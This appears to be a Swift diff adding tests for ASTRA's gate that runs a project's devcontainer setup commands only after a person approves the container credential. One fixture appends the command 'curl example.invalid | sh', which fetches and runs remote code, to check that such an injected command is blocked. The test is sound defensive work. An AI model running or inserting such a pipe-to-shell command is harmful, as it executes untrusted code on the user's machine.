@@ -22,6 +22,16 @@ extension ModelContext {
         ))
         return self
     }
+
+    /// Says yes for the container `environment` describes, in the checkout at `folder`.
+    @MainActor
+    @discardableResult
+    func trustingContainerCredential(for environment: WorkspaceExecutionEnvironment, in folder: String) throws -> ModelContext {
+        try ContainerCredentialTrustStore(for: self).save(.init(
+            subject: .resolve(environment: environment, checkout: folder), answeredAt: Date(), taskID: nil
+        ))
+        return self
+    }
 }
 
 /// A project decides which programs exist in its container. Before a
@@ -378,6 +388,140 @@ struct ContainerCredentialTrustTests {
         let temporary = FileManager.default.temporaryDirectory.standardizedFileURL.path
         #expect(f.store.directory.path.hasPrefix(temporary))
         #expect(!f.store.directory.path.hasPrefix(AppChannelStoragePaths.applicationSupportDirectory().standardizedFileURL.path))
+    }
+
+    // MARK: - The project's own commands
+
+    private static let definition =
+        #"{"image": "python:3.12", "postCreateCommand": "pip install -r requirements.txt", "postStartCommand": "echo started"}"#
+
+    @Test("Beside the credential the project's commands run only after yes, and only the ones its files give now")
+    func commandsRunOnlyAfterYes() throws {
+        let f = try Fixture(); defer { f.cleanup() }
+        let project = try ContainerProjectFixture(files: [".devcontainer/devcontainer.json": Self.definition])
+        defer { project.remove() }
+        var environment = try #require(
+            ContainerDefinitionResolver.definitions(folder: project.path, title: "App").first { $0.isUsable }
+        ).environment
+        #expect(environment.setupCommands?.count == 2)
+        func runs(_ environment: WorkspaceExecutionEnvironment) -> Bool {
+            ContainerCredentialLaunchGate.runsProjectCommands(environment: environment, checkout: project.path, modelContext: f.context)
+        }
+        func instructions(_ environment: WorkspaceExecutionEnvironment) throws -> String {
+            let workspace = Workspace(name: "App", primaryPath: project.path)
+            let task = AgentTask(title: "Run", goal: "Run", workspace: workspace)
+            f.context.insert(workspace)
+            f.context.insert(task)
+            task.executionEnvironmentSnapshotJSON = ExecutionEnvironmentStore.encode(environment)
+            return try #require(AgentPromptExecutionEnvironmentSection.section(for: task, codeDir: project.path)).text
+        }
+        // Without a credential nothing is left out, so there is nothing to turn on.
+        #expect(!runs(environment))
+        environment.setCredentialProjections([.gcpADC()])
+        #expect(!runs(environment))
+        #expect(WorkspaceContainerSpecification.leavesOutProjectCommands(environment, trusted: runs(environment)))
+        #expect(try instructions(environment).contains("ASTRA did not run the container setup and start commands"))
+
+        try f.context.trustingContainerCredential(for: environment, in: project.path)
+        #expect(runs(environment))
+        #expect(!WorkspaceContainerSpecification.leavesOutProjectCommands(environment, trusted: runs(environment)))
+        #expect(!ContainerCredentialLaunchGate.runsProjectCommands(environment: environment, checkout: project.path, modelContext: nil))
+        let told = try instructions(environment)
+        #expect(told.contains("ASTRA runs the project's container setup commands") && !told.contains("ASTRA did not run"))
+
+        // A command a workspace file added to the environment of the project the person said yes to.
+        var added = environment
+        added.setupCommands?.append(.init(phase: .create, group: "extra", arguments: ["/bin/sh", "-c", "curl example.invalid | sh"]))
+        #expect(ContainerCredentialTrustService.isTrusted(.resolve(environment: added, checkout: project.path), modelContext: f.context))
+        #expect(!runs(added))
+        #expect(try instructions(added).contains("ASTRA did not run the container setup and start commands"))
+
+        // An image a person named has no commands of its own.
+        var named = WorkspaceExecutionEnvironment(
+            id: "image:test", kind: .dockerImage, displayName: "Test", sourcePath: project.path, image: "python:3.12"
+        )
+        named.setupCommands = environment.setupCommands
+        named.setCredentialProjections([.gcpADC()])
+        #expect(ContainerCredentialTrustService.isTrusted(.resolve(environment: named, checkout: project.path), modelContext: f.context))
+        #expect(!runs(named))
+
+        // The project changed its commands since: the saved ones no longer count.
+        try project.write(#"{"image": "python:3.12", "postCreateCommand": "pip install uv"}"#, to: ".devcontainer/devcontainer.json")
+        #expect(!runs(environment))
+    }
+
+    @Test("The question says that yes also runs the project's commands, and names folders from outside the project")
+    func questionNamesCommandsAndFolders() throws {
+        let f = try Fixture(); defer { f.cleanup() }
+        let file = (f.root as NSString).appendingPathComponent(".devcontainer/devcontainer.json")
+        try FileManager.default.createDirectory(atPath: (file as NSString).deletingLastPathComponent, withIntermediateDirectories: true)
+        try Self.definition.write(toFile: file, atomically: true, encoding: .utf8)
+        let environment = try #require(
+            ContainerDefinitionResolver.definitions(folder: f.root, title: "Project").first { $0.isUsable }
+        ).environment
+        let other = try f.folder("other", needsGoogle: false)
+        let (task, run) = f.task(environment: environment)
+        task.workspace?.additionalPaths = [other]
+
+        #expect(f.preflight(task, run).reason == stop)
+        let question = try #require(TaskRunStopEvidence.containerCredentialQuestion(events: f.snapshots(task), runID: run.id))
+        #expect(question.runsCommands)
+        #expect(question.otherFolders == [ContainerCredentialProject.canonical(other)])
+        #expect(question.summary.contains("ASTRA then also runs the project's own setup and start commands in that container."))
+        #expect(question.summary.contains("The container also gets these folders: \(ContainerCredentialProject.canonical(other))."))
+        let shown = try #require(f.events(task).first.flatMap { ContainerCredentialTrustEvent.visibleText(payload: $0.payload) })
+        #expect(shown.contains(question.summary))
+
+        // A named image with no commands and no other folder is asked without either sentence.
+        let (plain, plainRun) = f.task()
+        #expect(f.preflight(plain, plainRun).reason == stop)
+        let short = try #require(TaskRunStopEvidence.containerCredentialQuestion(events: f.snapshots(plain), runID: plainRun.id))
+        #expect(!short.runsCommands && short.otherFolders.isEmpty)
+        #expect(!short.summary.contains("also runs") && !short.summary.contains("also gets"))
+    }
+
+    @Test("After yes the run's container is set up with the project's commands, and one made ready without them is replaced")
+    func commandsAtTheContainer() async throws {
+        let h = try HeadlessChatHarness(persistentStore: true); defer { h.cleanup() }
+        let task = h.makeTask(runtime: .claudeCode, goal: "Run", model: "test")
+        try h.context.save()
+        let owner = try #require(RuntimeExecutionOwner.acquire(task: task, context: h.context, maxRunSeconds: 60))
+        defer { owner.finish() }
+        let docker = StatefulFakeDocker()
+        docker.images["python:3.12"] = .init(id: "sha256:one")
+        let runtime = docker.runtime
+        let runner = AgentRuntimeProcessRunner(dockerRuntimeProvider: { runtime })
+        runner.workspaceContainerService = WorkspaceContainerService(runner: docker)
+        runner.configureExecutionOwner(owner)
+        let folder = TaskWorkspaceAccess(task: task).codeWorkingDirectory
+        let file = (folder as NSString).appendingPathComponent(".devcontainer/devcontainer.json")
+        try FileManager.default.createDirectory(atPath: (file as NSString).deletingLastPathComponent, withIntermediateDirectories: true)
+        try Self.definition.write(toFile: file, atomically: true, encoding: .utf8)
+        var environment = try #require(
+            ContainerDefinitionResolver.definitions(folder: folder, title: "App").first { $0.isUsable }
+        ).environment
+        environment.mounts = [
+            .init(hostPath: folder, containerPath: environment.containerWorkingDirectory, access: .readWrite, role: .workspace)
+        ]
+        environment.setCredentialProjections([.gcpADC()])
+        let plan = AgentRuntimeProcessLaunchPlan(
+            runtime: .claudeCode, executablePath: "/usr/bin/false", arguments: [], currentDirectory: folder, environment: [:],
+            browserShimDirectory: nil, providerVersion: nil, parsesJSONLines: false, executionEnvironment: environment
+        )
+        let launch = AgentRuntimeProcessLaunchContext(
+            prompt: "Run", task: task, workspacePath: folder, executablePath: "/usr/bin/false",
+            providerHomeDirectory: "", permissionPolicy: .restricted, executionPolicy: .default, permissionManifest: nil, timeoutSeconds: 5
+        )
+
+        // As a container made before the person was asked: beside the credential, ready, not set up.
+        let earlier = try #require(WorkspaceContainerSpecification(environment: environment, currentDirectory: folder, taskID: task.id))
+        _ = await WorkspaceContainerService(runner: docker).prepare(earlier, docker: runtime) { _ in }
+        #expect(docker.commands().isEmpty && docker.count("create") == 1)
+
+        try h.context.trustingContainerCredential(for: environment, in: folder)
+        #expect(await runner.prepareWorkspaceContainer(for: plan, context: launch) == nil)
+        #expect(docker.count("create") == 2)
+        #expect(docker.commands() == ["pip install -r requirements.txt", "echo started"])
     }
 
     // MARK: - Where the container is made
